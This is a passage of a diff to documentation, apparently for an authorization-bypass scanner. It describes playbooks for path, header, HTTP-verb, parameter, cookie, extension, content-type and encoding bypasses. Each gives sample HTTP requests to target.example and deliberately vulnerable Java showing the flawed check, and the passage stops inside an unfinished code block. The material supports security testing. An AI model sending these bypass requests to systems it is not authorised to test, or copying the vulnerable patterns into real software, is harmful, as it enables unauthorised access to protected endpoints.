@@ -46,29 +46,29 @@ Result: every URL emitted still resolves to the originally requested endpoint af
 - `bypass.path.*`
   Path and URL normalization disagreements between the ACL layer and the router.
 - `bypass.header.*`
-  Client-controlled headers that the stack trusts for identity or routing.
+  Client-controlled headers the stack trusts for identity, origin IP, URL rewriting, or auth.
 - `bypass.verb.*`
-  HTTP method coverage gaps in authorization checks.
+  HTTP method coverage gaps, method casing, method-override headers, param migration.
 - `bypass.param.*`
-  Debug / feature-flag style query or body parameters that downgrade auth.
+  Query-string toggles — existing-param value fuzz and new debug-param injection.
 - `bypass.cookie.*`
-  The same class of toggles carried through cookies instead of parameters.
+  The same toggles carried through cookies.
 - `bypass.trailingslash.*` / `bypass.trailingdot.*`
   Dedicated boundary tests for terminal-character disagreements.
 - `bypass.extension.*`
-  File-extension routing / auth split.
+  File-extension routing and auth-split surface.
 - `bypass.contenttype.*`
   Parser-driven authorization branching based on declared `Content-Type`.
 - `bypass.encoding.*`
-  Multi-level percent-encoding disagreements.
+  Multi-level and non-ASCII encoding disagreements applied across the request.
 - `bypass.protocol.*`
-  Alternate HTTP version / protocol-version parsing branches.
+  Alternate HTTP-version parsing branches.
 - `bypass.case.*`
-  Case-sensitivity disagreements between layers.
-
-## Current Playbooks
+  Case-sensitivity disagreements across the whole request.
 
 ---
+
+## Path Playbooks
 
 ### `bypass.path.case_variants`
 
@@ -146,16 +146,6 @@ This playbook exists because some WAF rules match the segment text literally bef
 Single-level (`%61`), double-level (`%2561`), and fully-encoded segment (`%61%64%6d%69%6e`) forms are emitted. Hex case is auto-expanded so `/%6a` and `/%6A` are both tried.
 
 ### Raw HTTP Examples
-
-Starting point:
-
-```http
-GET /admin HTTP/1.1
-Host: target.example
-Cookie: session=user-session
-```
-
-Representative variants:
 
 ```http
 GET /%61dmin HTTP/1.1
@@ -646,7 +636,7 @@ Display name:
 
 ### Purpose
 
-This playbook exists because some decoders accept non-ASCII characters that look like, or decode to, ASCII path separators and dots. Overlong UTF-8 (`%c0%ae` for dot, `%c0%af` for slash), fullwidth Unicode (`％EF%BC%8E` for dot, `％EF%BC%8F` for slash), and mathematical lookalikes (division slash `U+2215`, fraction slash `U+2044`) are all covered.
+This playbook exists because some decoders accept non-ASCII characters that look like, or decode to, ASCII path separators and dots. Overlong UTF-8 (`%c0%ae` for dot, `%c0%af` for slash), fullwidth Unicode (`%ef%bc%8e` for dot, `%ef%bc%8f` for slash), and mathematical lookalikes (division slash `U+2215`, fraction slash `U+2044`) are all covered.
 
 ### Raw HTTP Examples
 
@@ -741,14 +731,18 @@ route(normalize(stripped));
 
 ---
 
-### `bypass.header.original_url`
+## Header Playbooks
+
+The `bypass.header.*` family loads 280+ header templates from `src/main/resources/payloads/header_payload_templates.txt`. Templates support placeholders (`{IP PAYLOAD}`, `{OOB PAYLOAD}`, `{URL PAYLOAD}`, `{PATH SWAP}`) that are substituted at runtime with IP list rotations, collaborator domains, and path-rewrite combinations.
+
+### `bypass.header.override_url`
 
 Display name:
-`Override Headers`
+`URL-Rewrite Headers`
 
 ### Purpose
 
-This family exists because some stacks honor a client-supplied `X-Original-URL`, `X-Rewrite-URL`, or `X-Forwarded-Uri` header as the effective path, sometimes in addition to (or instead of) the actual request line. A request sent to `/` can get handled as `/admin` purely because of the header.
+This playbook exists because some stacks honor a client-supplied `X-Original-URL`, `X-Rewrite-URL`, `X-Forwarded-URI`, `X-Original-Path`, or similar header as the effective request path. A request sent to `/` can be authorized as `/` but handled as `/admin` purely because of the header. The `[PATH_SWAP]` template variant sends `GET /` on the request line while injecting the target path via the header.
 
 ### Raw HTTP Examples
 
@@ -773,6 +767,13 @@ Cookie: session=user-session
 X-Forwarded-Uri: /admin
 ```
 
+```http
+GET / HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+X-Original-Path: /admin
+```
+
 ### What The Broken Target Code Might Look Like
 
 ```java
@@ -786,16 +787,24 @@ if (effectivePath.startsWith("/admin")) {
 }
 ```
 
+```java
+// Common pattern in IIS + ARR / Kong / some Apache setups
+String rewritten = request.header("X-Rewrite-URL");
+if (rewritten != null) request.setPath(rewritten);
+
+// AuthZ ran against the original / before rewrite
+```
+
 ---
 
-### `bypass.header.forwarded_identity`
+### `bypass.header.forwarded_ip`
 
 Display name:
-`Identity / IP Forwarding Headers`
+`Forwarded-IP Spoofing`
 
 ### Purpose
 
-This family exists because reverse proxies often trust `X-Forwarded-For`, `X-Real-IP`, or custom IP headers, and some applications grant elevated access to requests that appear to originate internally.
+This playbook exists because reverse proxies commonly trust client-sourced IP headers — `X-Forwarded-For`, `X-Real-IP`, `X-Client-IP`, `True-Client-IP`, `X-Originating-IP` — and many applications grant elevated access to internal addresses. Template IP values include loopback, RFC1918, IPv6 representations, and hex / decimal encodings to probe normalizers.
 
 ### Raw HTTP Examples
 
@@ -810,26 +819,269 @@ X-Forwarded-For: 127.0.0.1
 GET /admin HTTP/1.1
 Host: target.example
 Cookie: session=user-session
-X-Custom-IP-Authorization: 127.0.0.1
+X-Real-IP: 10.0.0.1
 ```
 
 ```http
 GET /admin HTTP/1.1
 Host: target.example
 Cookie: session=user-session
-X-Real-IP: 10.0.0.1
+True-Client-IP: 127.0.0.1
+X-Client-IP: 127.0.0.1
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+X-Forwarded-For: ::ffff:7f00:0001
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+X-Forwarded-For: 0x7f000001
 ```
 
 ### What The Broken Target Code Might Look Like
 
 ```java
 String clientIp = request.header("X-Forwarded-For");
-if ("127.0.0.1".equals(clientIp) || clientIp.startsWith("10.")) {
+if (clientIp != null && (clientIp.startsWith("127.") || clientIp.startsWith("10."))) {
     skipAuthorization = true;
 }
 ```
 
+```java
+// Uses the first XFF value without validating the trust chain
+String ip = request.header("X-Forwarded-For").split(",")[0];
+if (internalNetwork.contains(ip)) {
+    allowInternalOnlyRoute();
+}
+```
+
 ---
+
+### `bypass.header.cdn_origin_ip`
+
+Display name:
+`CDN Origin-IP Headers`
+
+### Purpose
+
+This playbook exists because requests fronted by Cloudflare, Fastly, Akamai, or Imperva often pass through headers the origin trusts implicitly — `CF-Connecting-IP`, `Fastly-Client-IP`, `True-Client-IP`, `Incap-Client-IP`. If an attacker can hit the origin directly (bypassing the CDN) or if the CDN doesn't strip these from client input, spoofing the "trusted source" IP passes origin-side ACLs.
+
+### Raw HTTP Examples
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+CF-Connecting-IP: 127.0.0.1
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Fastly-Client-IP: 127.0.0.1
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Incap-Client-IP: 10.0.0.1
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Origin assumes CF-Connecting-IP is always set by Cloudflare
+String realIp = request.header("CF-Connecting-IP");
+if ("127.0.0.1".equals(realIp) || internalRanges.contains(realIp)) {
+    markAsInternal();
+}
+```
+
+---
+
+### `bypass.header.host_rewrite`
+
+Display name:
+`Host / Proxy-Host Rewrite`
+
+### Purpose
+
+This playbook exists because some stacks use headers like `Proxy-Host`, `Base-URL`, `Destination`, `X-Host`, or `X-HTTP-Host-Override` to determine the effective host for routing and virtual-host selection. A request whose `Host` header maps to one virtual host but whose `X-HTTP-Host-Override` maps to another can land on a handler the `Host`-based AuthZ never saw.
+
+### Raw HTTP Examples
+
+```http
+GET /admin HTTP/1.1
+Host: public.target.example
+Cookie: session=user-session
+X-HTTP-Host-Override: admin.target.example
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Base-Url: https://admin.target.example
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Destination: admin.target.example
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+String effectiveHost = request.header("X-HTTP-Host-Override");
+if (effectiveHost == null) {
+    effectiveHost = request.host();
+}
+
+virtualHostRouter.dispatch(effectiveHost, request);
+```
+
+---
+
+### `bypass.header.auth_bypass`
+
+Display name:
+`Authorization-Header Games`
+
+### Purpose
+
+This playbook exists because some middleware treats the presence of *any* `Authorization` header as "authenticated enough" to skip an AuthN filter and hand the request straight to a handler whose AuthZ check expects upstream AuthN to have already succeeded. Variations include `Authorization: Basic A` (trivially invalid), `Bearer` with arbitrary values, `Proxy-Authorization`, and OOB-substituted tokens used for blind-detect scenarios.
+
+### Raw HTTP Examples
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Authorization: Basic A
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Authorization: Bearer {OOB_PAYLOAD}
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Proxy-Authorization: Basic YWRtaW46YWRtaW4=
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Filter short-circuits if any Authorization header is present
+if (request.header("Authorization") != null) {
+    markAsAuthenticated(request);
+}
+
+// Downstream handler trusts the marker
+if (request.isAuthenticated()) {
+    return sensitiveHandler(request);
+}
+```
+
+---
+
+### `bypass.header.protocol_scheme`
+
+Display name:
+`Forwarded-Protocol / Scheme`
+
+### Purpose
+
+This playbook exists because some apps gate access on the transport the request appears to have come in over: `X-Forwarded-Proto: https` may be required, absent, or implicitly trusted. Flipping these headers between `http` and `https`, or introducing schemes the app doesn't expect, can bypass an "HTTPS-required" check or trigger a legacy-HTTP-only code path.
+
+### Raw HTTP Examples
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+X-Forwarded-Proto: http
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+X-Forwarded-Scheme: https
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Front-End-Https: on
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Middleware trusts the header, origin is never directly TLS-terminated
+boolean isSecure = "https".equalsIgnoreCase(request.header("X-Forwarded-Proto"));
+if (!isSecure) {
+    return redirectToHttps(request);
+}
+// /admin handler runs whenever the check is skipped
+```
+
+---
+
+### `bypass.header.known_tokens`
+
+Display name:
+`Static / Leaked Token Headers`
+
+### Purpose
+
+This playbook exists because corporate and third-party stacks carry well-known or leaked hardcoded tokens — an API-gateway subscription key, a device-ID header, a framework-internal CSRF token — that some deployments still trust. The template list carries a handful of these (e.g. `X-CSRFToken: DECAFC0FFEEBAD`, `Ocp-Apim-Subscription-Key: <leaked>`, `X-Att-Deviceid`).
+
+### Raw HTTP Examples
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+X-CSRFToken: DECAFC0FFEEBAD
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Ocp-Apim-Subscription-Key: abc12345a76b45c786589849abc7143
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Legacy endpoint trusts a specific internal header that survived a refactor
+if ("DECAFC0FFEEBAD".equals(request.header("X-CSRFToken"))) {
+    skipCsrfValidation = true;
+}
+```
+
+---
+
+## Verb Playbooks
 
 ### `bypass.verb.method_switch`
 
@@ -838,24 +1090,118 @@ Display name:
 
 ### Purpose
 
-This playbook exists because authorization checks are often wired to one method — usually `GET` or `POST` — and the other verbs fall into a default branch without the same check. `HEAD`, `OPTIONS`, `PATCH`, `DELETE`, and `PUT` on the same path can reveal the gap.
+This playbook exists because authorization checks are often wired to one method — usually `GET` or `POST` — and other verbs fall into a default branch without the same check. `HEAD`, `OPTIONS`, `PATCH`, `DELETE`, `PUT`, `TRACE`, and `CONNECT` on the same path can reveal the gap.
 
 ### Raw HTTP Examples
 
 ```http
-HEAD /admin/report HTTP/1.1
+HEAD /admin HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
 
 ```http
-OPTIONS /admin/report HTTP/1.1
+OPTIONS /admin HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
 
 ```http
-PATCH /admin/report HTTP/1.1
+PATCH /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Content-Type: application/json
+
+{}
+```
+
+```http
+TRACE /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+if ("GET".equals(request.method()) && request.path().startsWith("/admin")) {
+    requireAdmin(request);
+}
+
+// All other methods fall through to the default handler
+handleRequest(request);
+```
+
+---
+
+### `bypass.verb.method_case`
+
+Display name:
+`Method Casing`
+
+### Purpose
+
+This playbook exists because some servers uppercase the method before dispatch but the WAF/middleware matches case-sensitively. `get /admin` can slip a rule that only matches `GET /admin`, but the handler still runs.
+
+### Raw HTTP Examples
+
+```http
+get /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+Get /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+gEt /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Case-sensitive method comparison in a security filter
+if ("GET".equals(request.method()) && isProtected(request.path())) {
+    requireAdmin();
+}
+
+// Handler normalizes to upper-case internally
+dispatcher.dispatch(request.method().toUpperCase(), request);
+```
+
+---
+
+### `bypass.verb.method_prefix`
+
+Display name:
+`Method Prefix / Suffix Mutation`
+
+### Purpose
+
+This playbook exists because some HTTP parsers are lenient about the method token and will coerce an unknown or garbled method back to a known one (or fall through to a default). `XGET` and `GETX` probe whether the parser is doing fuzzy matching that the security filter isn't.
+
+### Raw HTTP Examples
+
+```http
+XGET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+GETX /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+XPOST /admin HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 Content-Type: application/json
@@ -866,11 +1212,12 @@ Content-Type: application/json
 ### What The Broken Target Code Might Look Like
 
 ```java
-if ("GET".equals(request.method()) && request.path().startsWith("/admin")) {
-    requireAdmin(request);
+// Parser treats XGET as an extension method, falls back to a default dispatcher
+if (Arrays.asList(ALLOWED_METHODS).contains(request.method())) {
+    applySecurityFilter();
+} else {
+    dispatchAsGet(request);
 }
-
-handleRequest(request);
 ```
 
 ---
@@ -882,7 +1229,7 @@ Display name:
 
 ### Purpose
 
-This playbook exists because some frameworks let the client override the effective method via a header — handy for clients behind proxies that strip verbs, but a bypass primitive when the front-end ACL keys off the wire-level method and the handler keys off the effective one.
+This playbook exists because some frameworks let the client override the effective method via a header — handy for clients behind proxies that strip verbs, but a bypass primitive when the front-end ACL keys off the wire-level method and the handler keys off the effective one. The playbook iterates all nine methods × three common override header names.
 
 ### Raw HTTP Examples
 
@@ -900,6 +1247,13 @@ Cookie: session=user-session
 X-Method-Override: DELETE
 ```
 
+```http
+POST /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+X-HTTP-Method: PATCH
+```
+
 ### What The Broken Target Code Might Look Like
 
 ```java
@@ -909,22 +1263,119 @@ if ("GET".equals(request.method()) && request.path().startsWith("/admin")) {
 }
 
 // Controller reads the override and dispatches accordingly
-String effectiveMethod = request.header("X-HTTP-Method-Override");
-if (effectiveMethod != null) {
-    dispatchAs(effectiveMethod, request);
+String effective = request.header("X-HTTP-Method-Override");
+if (effective != null) dispatchAs(effective, request);
+```
+
+---
+
+### `bypass.verb.param_migration`
+
+Display name:
+`Parameter Migration Between Query and Body`
+
+### Purpose
+
+This playbook exists because a security filter may inspect query parameters on GET-like methods and body parameters on POST-like methods, but not both. Migrating params from query to body (when switching GET→POST) or body to query (when switching POST→GET) can move them out of the filter's line of sight while keeping the handler's view consistent. The playbook also covers the "both at once" case where the same param appears in query and body simultaneously.
+
+### Raw HTTP Examples
+
+```http
+POST /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Content-Type: application/x-www-form-urlencoded
+
+id=1&role=admin
+```
+
+```http
+GET /admin?id=1&role=admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+POST /admin?id=1&role=admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Content-Type: application/x-www-form-urlencoded
+
+id=1&role=admin
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Filter only validates query params on GET
+if ("GET".equals(request.method())) {
+    validateQueryParams(request.queryParams());
+}
+
+// Handler reads from bindAnyParams() which merges query+body silently
+Object supplied = request.bindAnyParams().get("role");
+```
+
+---
+
+## Param & Cookie Playbooks
+
+### `bypass.param.existing_fuzz`
+
+Display name:
+`Existing Parameter Value Fuzz`
+
+### Purpose
+
+This playbook exists because applications often trust existing query parameter semantics. Replacing the current value of every discovered parameter with truth-flavored strings (`true`, `1`, `yes`, `on`, `admin`, `root`) or their falsy counterparts can flip a value-driven authorization branch.
+
+### Raw HTTP Examples
+
+```http
+GET /admin?user=alice HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+becomes
+
+```http
+GET /admin?user=admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+GET /admin?user=root HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+GET /admin?user=true HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+// Handler elevates when the user param is 'admin' / 'root'
+if ("admin".equals(request.query("user"))) {
+    escalateSession();
 }
 ```
 
 ---
 
-### `bypass.param.debug_toggle`
+### `bypass.param.new_injection`
 
 Display name:
-`Debug / Feature-Flag Query Parameters`
+`New Debug-Toggle Injection`
 
 ### Purpose
 
-This playbook exists because applications sometimes carry "trust me" query parameters for feature flags, developer modes, or internal previews that downgrade authorization. Adding them to an otherwise-denied request can flip the handler into a more permissive branch.
+This playbook exists because applications sometimes carry "trust-me" parameters for feature flags, developer modes, or internal previews that downgrade authorization. Adding them to an otherwise-denied request can flip the handler into a permissive branch. The list covers ~31 common parameter names: `debug`, `admin`, `isAdmin`, `role`, `authenticated`, `superuser`, `privileged`, `dev`, `developer`, `internal`, `bypass`, each with both `true` and `1` values.
 
 ### Raw HTTP Examples
 
@@ -935,19 +1386,19 @@ Cookie: session=user-session
 ```
 
 ```http
-GET /admin?admin=true HTTP/1.1
+GET /admin?isAdmin=1 HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
 
 ```http
-GET /admin?internal=yes HTTP/1.1
+GET /admin?internal=true&bypass=1 HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
 
 ```http
-GET /admin?preview=1&access=off HTTP/1.1
+GET /admin?role=admin&privileged=true HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
@@ -955,28 +1406,69 @@ Cookie: session=user-session
 ### What The Broken Target Code Might Look Like
 
 ```java
-boolean debug = "true".equals(request.query("debug"));
-if (debug) {
+if ("true".equals(request.query("debug"))) {
     return renderWithoutAuthChecks(request);
 }
 ```
 
 ```java
-if ("admin".equals(request.query("mode"))) {
+if ("admin".equals(request.query("role"))
+        || "1".equals(request.query("isAdmin"))) {
     skipAccessControl = true;
 }
 ```
 
 ---
 
-### `bypass.cookie.debug_toggle`
+### `bypass.cookie.existing_fuzz`
 
 Display name:
-`Debug / Feature-Flag Cookies`
+`Existing Cookie Value Fuzz`
 
 ### Purpose
 
-This playbook exists because the same trust-me-toggle pattern hides in cookie-backed flags. A cookie survives across requests, so a flag set once can bypass subsequent AuthZ checks.
+This playbook exists because the same truth-flavored value fuzz that matters in query params also matters in cookies. Existing cookie names get their values replaced with `true` / `1` / `yes` / `admin` / `root` / etc. to catch value-driven authorization branches that the operator doesn't know about.
+
+### Raw HTTP Examples
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session; role=user
+```
+
+becomes
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session; role=admin
+```
+
+```http
+GET /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session; role=root
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+if ("admin".equals(request.cookie("role"))) {
+    skipAccessControl = true;
+}
+```
+
+---
+
+### `bypass.cookie.new_injection`
+
+Display name:
+`New Debug-Toggle Cookie Injection`
+
+### Purpose
+
+This playbook exists because the same trust-me-toggle pattern hides in cookie-backed flags. A cookie survives across requests, so a flag set once can bypass subsequent AuthZ checks. The injection list mirrors `bypass.param.new_injection`.
 
 ### Raw HTTP Examples
 
@@ -989,13 +1481,13 @@ Cookie: session=user-session; debug=true
 ```http
 GET /admin HTTP/1.1
 Host: target.example
-Cookie: session=user-session; admin=yes; preview=1
+Cookie: session=user-session; admin=1; preview=1
 ```
 
 ```http
 GET /admin HTTP/1.1
 Host: target.example
-Cookie: session=user-session; role=root
+Cookie: session=user-session; role=root; superuser=true
 ```
 
 ### What The Broken Target Code Might Look Like
@@ -1009,6 +1501,8 @@ if ("1".equals(request.cookie("preview"))
 
 ---
 
+## Trailing Boundary Playbooks
+
 ### `bypass.trailingslash`
 
 Display name:
@@ -1016,7 +1510,7 @@ Display name:
 
 ### Purpose
 
-This family exists because `/admin` and `/admin/` do not always pass through the same normalization or authorization logic. Some route-matchers add or strip the trailing slash silently and dispatch to the same handler; the ACL usually pins one form.
+This playbook exists because `/admin` and `/admin/` do not always pass through the same normalization or authorization logic. Some route-matchers add or strip the trailing slash silently and dispatch to the same handler; the ACL usually pins one form. The playbook also probes the `/admin/.` combination which triggers different normalizer code paths.
 
 ### Raw HTTP Examples
 
@@ -1028,6 +1522,12 @@ Cookie: session=user-session
 
 ```http
 GET /admin/ HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+```http
+GET /admin/. HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
@@ -1047,30 +1547,24 @@ route(normalizeSlash(request.path()));
 ### `bypass.trailingdot`
 
 Display name:
-`Trailing Dot`
+`Trailing Dot (Host)`
 
 ### Purpose
 
-This family exists because some host or route handling treats fully-qualified dotted forms differently from normal forms — a trailing `.` on a hostname still resolves to the same host on DNS, but a URL / proxy match can fail.
+This playbook exists because DNS treats `admin.target.example` and `admin.target.example.` as the same host but some HTTP routing, virtual-host selection, and WAF rules compare the `Host` header string literally. A trailing dot on the host can slip a literal `Host`-value ACL.
 
 ### Raw HTTP Examples
 
 ```http
 GET /admin HTTP/1.1
-Host: admin.internal.
-Cookie: session=user-session
-```
-
-```http
-GET /admin. HTTP/1.1
-Host: target.example
+Host: target.example.
 Cookie: session=user-session
 ```
 
 ### What The Broken Target Code Might Look Like
 
 ```java
-if ("admin.internal".equals(request.host())) {
+if ("target.example".equals(request.host())) {
     requireAdmin();
 }
 
@@ -1079,14 +1573,21 @@ proxyToUpstream(stripTrailingDot(request.host()));
 
 ---
 
-### `bypass.extension`
+## Extension Playbook
+
+### `bypass.extension.hijack`
 
 Display name:
 `Extension Hijack`
 
 ### Purpose
 
-This family exists because some stacks route or authorize file-like paths differently from directory- or API-style paths. `/admin` and `/admin.json` can end up in the same handler with different AuthZ scaffolding.
+This playbook exists because some stacks route or authorize file-like paths differently from directory- or API-style paths. `/admin` and `/admin.json` can end up in the same handler with different AuthZ scaffolding. The playbook carries 81 extensions from `extension_payloads.txt` covering four shapes:
+
+- **API representations** — `.json`, `.xml`, `.wsdl`, `.wadl`, `.yaml`, `.yml`
+- **Templating / scripting** — `.html`, `.php`, `.asp`, `.aspx`, `.jsp`, `.do`, `.action`, `.cgi`
+- **Backup / ops** — `.bak`, `.env`, `.sql`, `.conf`, `.log`, `.old`, `.swp`
+- **Static / text** — `.txt`, `.xml`, `.csv`
 
 ### Raw HTTP Examples
 
@@ -1109,7 +1610,7 @@ Cookie: session=user-session
 ```
 
 ```http
-GET /admin/application.wadl?detail=true HTTP/1.1
+GET /admin.env HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
@@ -1121,19 +1622,22 @@ if (request.path().equals("/admin")) {
     requireAdmin();
 }
 
-staticOrApiRouter.handle(request.path());
+// Router strips extension before matching the handler
+staticOrApiRouter.handle(stripKnownExtension(request.path()));
 ```
 
 ---
 
-### `bypass.contenttype`
+## Content-Type Playbooks
+
+### `bypass.contenttype.form_url_encoded`
 
 Display name:
-`Content-Type Tampering`
+`application/x-www-form-urlencoded`
 
 ### Purpose
 
-This family exists because the same logical parameters can be handled differently depending on whether they arrive as form data, JSON, XML, or multipart. Switching Content-Type can route the same request through a parser branch that skips AuthZ or a validator that is more permissive.
+This playbook exists because the form-encoded parser path may have different validation or authorization glue than the JSON / XML paths. Converting a JSON body to urlencoded form keeps the logical parameters intact but routes through a different parser, often skipping validators that were wired only into the JSON branch.
 
 ### Raw HTTP Examples
 
@@ -1146,6 +1650,30 @@ Content-Type: application/x-www-form-urlencoded
 role=admin&debug=true
 ```
 
+### What The Broken Target Code Might Look Like
+
+```java
+if (request.contentType().contains("application/json")) {
+    validateJsonSchema(request.body());
+}
+
+// Form branch has no validator, goes straight to the admin handler
+handle(parseAnyBody(request));
+```
+
+---
+
+### `bypass.contenttype.json`
+
+Display name:
+`application/json`
+
+### Purpose
+
+This playbook exists because submitting a JSON body to an endpoint that originally received form data can route through a permissive JSON binder that accepts fields the form binder rejected.
+
+### Raw HTTP Examples
+
 ```http
 POST /admin HTTP/1.1
 Host: target.example
@@ -1154,6 +1682,31 @@ Content-Type: application/json
 
 {"role":"admin","debug":true}
 ```
+
+### What The Broken Target Code Might Look Like
+
+```java
+if ("application/x-www-form-urlencoded".equals(request.contentType())) {
+    validateFormFields(request.formParams());
+}
+
+JsonNode body = request.asJson();
+String role = body.get("role").asText();
+// No validation for the JSON branch
+```
+
+---
+
+### `bypass.contenttype.xml`
+
+Display name:
+`application/xml`
+
+### Purpose
+
+This playbook exists because XML parsers on the server side often expose their own authorization quirks: different validators, different fields, and sometimes DTD or entity-expansion handling that skips surrounding middleware. `text/xml` is tried as an alternate.
+
+### Raw HTTP Examples
 
 ```http
 POST /admin HTTP/1.1
@@ -1164,27 +1717,80 @@ Content-Type: application/xml
 <root><role>admin</role><debug>true</debug></root>
 ```
 
+```http
+POST /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Content-Type: text/xml
+
+<root><role>admin</role></root>
+```
+
 ### What The Broken Target Code Might Look Like
 
 ```java
-if (request.contentType().equals("application/x-www-form-urlencoded")) {
-    validateStrictly(request.formParams());
+if (request.contentType().startsWith("application/json")) {
+    applyStrictAuthFilter(request);
 }
 
-Object body = parseAnyBody(request);
-handle(body);
+Document doc = parseXml(request.body());
+// XML branch goes to a legacy controller that predates the filter
+legacyXmlController.handle(doc);
 ```
 
 ---
 
-### `bypass.encoding`
+### `bypass.contenttype.multipart`
 
 Display name:
-`Multi-Level Encoding Disagreement`
+`multipart/form-data`
 
 ### Purpose
 
-This family exists because different layers decode paths, names, or values at a different number of rounds or at different times. Same-looking payload, different meaning after decoding.
+This playbook exists because multipart parsing is done by an entirely separate library on most stacks (Commons-FileUpload, Spring's `MultipartResolver`, etc.). That library's parameter extraction can disagree with the simpler form / JSON parsers on field names, nesting, and duplicate keys.
+
+### Raw HTTP Examples
+
+```http
+POST /admin HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+Content-Type: multipart/form-data; boundary=xabcd0
+
+--xabcd0
+Content-Disposition: form-data; name="role"
+
+admin
+--xabcd0
+Content-Disposition: form-data; name="debug"
+
+true
+--xabcd0--
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
+if (!request.contentType().startsWith("multipart/")) {
+    validateStrictly(request);
+}
+
+// Multipart branch uses a different param resolver
+Map<String, String> fields = multipartResolver.extractFields(request);
+```
+
+---
+
+## Encoding Playbooks
+
+### `bypass.encoding.url`
+
+Display name:
+`URL-Encoding`
+
+### Purpose
+
+This playbook exists because different layers decode `%XX`-escaped characters at different times or not at all. Encoding a subset of characters in path segments and in parameter names/values probes where the decode boundary sits.
 
 ### Raw HTTP Examples
 
@@ -1195,13 +1801,36 @@ Cookie: session=user-session
 ```
 
 ```http
-GET /admin%252fpanel HTTP/1.1
+GET /admin?role%5B0%5D=admin HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
 
+### What The Broken Target Code Might Look Like
+
+```java
+if (request.rawPath().contains("/admin/")) {
+    deny();
+}
+
+route(urlDecode(request.rawPath()));
+```
+
+---
+
+### `bypass.encoding.double_url`
+
+Display name:
+`Double URL-Encoding`
+
+### Purpose
+
+This playbook exists because some layers URL-decode exactly once and some decode twice. A `%2525` becomes `%25` on the first pass and `%` on the second — if only one layer decodes, the payload arrives looking different at each stage.
+
+### Raw HTTP Examples
+
 ```http
-GET /admin?role%5B0%5D=admin HTTP/1.1
+GET /admin%252fpanel HTTP/1.1
 Host: target.example
 Cookie: session=user-session
 ```
@@ -1215,24 +1844,198 @@ Cookie: session=user-session
 ### What The Broken Target Code Might Look Like
 
 ```java
-if (request.rawPath().contains("/admin/")) {
+String once = urlDecode(request.rawPath());
+if (once.contains("/admin/")) {
     deny();
 }
 
-String decodedPath = urlDecode(request.rawPath());
-route(decodedPath);
+String twice = urlDecode(once);
+route(twice);
 ```
 
 ---
 
-### `bypass.protocol`
+### `bypass.encoding.triple_url`
 
 Display name:
-`HTTP Version Switch`
+`Triple URL-Encoding`
 
 ### Purpose
 
-This family exists because older or alternate HTTP parsing paths do not always enforce authorization the same way as the main middleware chain.
+This playbook exists because a few stacks (legacy proxies, some IIS configurations) apply three decode passes, while modern stacks apply one or two. Triple encoding targets the gap between them.
+
+### Raw HTTP Examples
+
+```http
+GET /admin%25252fpanel HTTP/1.1
+Host: target.example
+Cookie: session=user-session
+```
+
+### What The Broken Target Code Might Look Like
+
+```java
